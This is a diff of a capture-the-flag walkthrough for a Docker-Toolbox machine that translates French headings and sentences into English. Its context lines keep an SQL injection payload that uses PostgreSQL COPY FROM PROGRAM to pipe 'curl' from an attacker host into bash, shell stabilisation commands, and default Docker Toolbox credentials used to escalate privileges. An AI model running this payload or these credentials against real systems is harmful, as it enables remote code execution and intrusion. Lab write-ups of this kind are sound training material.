@@ -94,7 +94,7 @@ Docker-Toolbox is a set of tools used to manage Docker containers on older or no
 
 <figure><img src="../../../.gitbook/assets/{935D2D22-2222-4690-9FE7-B3438E85F2A0}.png" alt=""><figcaption></figcaption></figure>
 
-**Possibles utilisateurs :**
+**Possible users:**
 
 * Christine Rooster
 * Brandon Sharp
@@ -119,7 +119,7 @@ username: '
 password: '
 ```
 
-Une erreur SQL apparaît, indiquant une base PostgreSQL avec `pg_query`.
+A SQL error appears, indicating a PostgreSQL backend using `pg_query`.
 
 <figure><img src="../../../.gitbook/assets/{AC8CAE76-3B57-4888-B929-D7142B0ABC88}.png" alt=""><figcaption></figcaption></figure>
 
@@ -193,7 +193,7 @@ username=';COPY cmd_exec FROM PROGRAM 'curl http://10.10.14.3/ | bash';-- -&pass
 
 #### **Stabilisation du Terminal**
 
-Pour rendre le shell interactif et confortable :
+To make the shell interactive and comfortable:
 
 ```bash
 script /dev/null -c bash
@@ -206,7 +206,7 @@ export SHELL=bash
 stty rows 44 columns 184
 ```
 
-#### This will make it possible to work much more efficiently and above all more comfortable. <a href="#cela-permettra-de-travailler-de-maniere-beaucoup-plus-efficace-et-surtout-plus-confortable" id="cela-permettra-de-travailler-de-maniere-beaucoup-plus-efficace-et-surtout-plus-confortable"></a>
+#### Stabilize the shell for more comfortable work. <a href="#stabilize-the-shell" id="stabilize-the-shell"></a>
 
 ## Privilege raising:
 
@@ -236,7 +236,7 @@ Port 22 is open, which means we can try a SSH connection to the machine in the c
 
 The default IDs for Docker Toolbox are:
 
-* **Utilisateur** : `docker`
+* **User**: `docker`
 * **Password**: `tcuser`
 
 We now try to connect to the container via SSH using this information. Once connected to the machine, we notice that we have access to the root of the container with user `docker`.
